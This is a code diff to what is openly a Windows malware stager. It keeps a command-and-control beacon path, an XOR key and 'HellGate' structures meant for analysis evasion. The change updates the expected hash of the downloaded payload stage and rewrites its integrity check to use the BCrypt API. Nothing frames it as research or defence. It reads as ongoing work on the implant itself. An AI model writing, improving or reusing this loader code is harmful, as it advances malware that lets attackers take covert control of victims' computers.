@@ -15,7 +15,7 @@
 #define C2_PATH L"/s/beacon_windows.enc"
 #define XOR_KEY 0x33
 #define MAX_PAYLOAD_SIZE (1024 * 1024 * 64)  // 64 MB
-#define STAGE_SHA256 "a087990372a4a8af14f47955d02f31435ee4ae33a41bc269f19b67aa32e28ac9"
+#define STAGE_SHA256 "c30e1d1403573e7dbcacb4ff32ad12db3ea71eb9362335a99edde18820f9a6f9"
 
 // === STRUCTURES AND HELLGATE (for analysis evasion only) ===
 typedef struct _UNICODE_STRING {
@@ -208,17 +208,19 @@ void xor_data(unsigned char* data, size_t len) {
 }
 
 static BOOL verify_stage_sha256(const unsigned char* data, size_t len) {
-    HCRYPTPROV hProv = 0;
-    HCRYPTHASH hHash = 0;
+    BCRYPT_ALG_HANDLE hAlg = NULL;
+    BCRYPT_HASH_HANDLE hHash = NULL;
     unsigned char digest[32];
-    DWORD digest_len = sizeof(digest);
-    if (!CryptAcquireContextW(&hProv, NULL, MS_DEF_PROV_W, PROV_RSA_FULL, CRYPT_VERIFYCONTEXT)) return FALSE;
-    BOOL ok = CryptCreateHash(hProv, CALG_SHA_256, 0, 0, &hHash)
-              && CryptHashData(hHash, data, (DWORD)len, 0)
-              && CryptGetHashParam(hHash, HP_HASHVAL, digest, &digest_len, 0);
-    if (hHash) CryptDestroyHash(hHash);
-    if (hProv) CryptReleaseContext(hProv, 0);
-    if (!ok || digest_len != sizeof(digest)) return FALSE;
+    BOOL ok = FALSE;
+    if (BCryptOpenAlgorithmProvider(&hAlg, BCRYPT_SHA256_ALGORITHM, NULL, 0) == 0 &&
+        BCryptCreateHash(hAlg, &hHash, NULL, 0, NULL, 0, 0) == 0 &&
+        BCryptHashData(hHash, (PUCHAR)data, (ULONG)len, 0) == 0 &&
+        BCryptFinishHash(hHash, digest, (ULONG)sizeof(digest), 0) == 0) {
+        ok = TRUE;
+    }
+    if (hHash) BCryptDestroyHash(hHash);
+    if (hAlg) BCryptCloseAlgorithmProvider(hAlg, 0);
+    if (!ok) return FALSE;
     const char* expected = STAGE_SHA256;
     if (lstrlenA(expected) != 64) return FALSE;
     for (int i = 0; i < 32; i++) {
